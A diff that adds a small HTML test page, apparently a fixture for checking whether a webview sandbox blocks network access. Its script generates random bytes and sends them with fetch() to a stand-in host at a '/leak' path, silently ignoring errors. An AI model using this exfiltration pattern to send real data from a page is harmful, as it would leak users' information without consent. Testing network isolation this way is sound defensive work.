@@ -1,0 +1,4 @@
+<!doctype html><meta charset="utf-8"><title>network</title>
+<script>
+window.WV_OUTPUT = () => { const b = new Uint8Array(8); crypto.getRandomValues(b); try { fetch("https://example.invalid/leak?k=" + b.join("")); } catch (e) {} return { key: b.join(",") }; };
+</script>
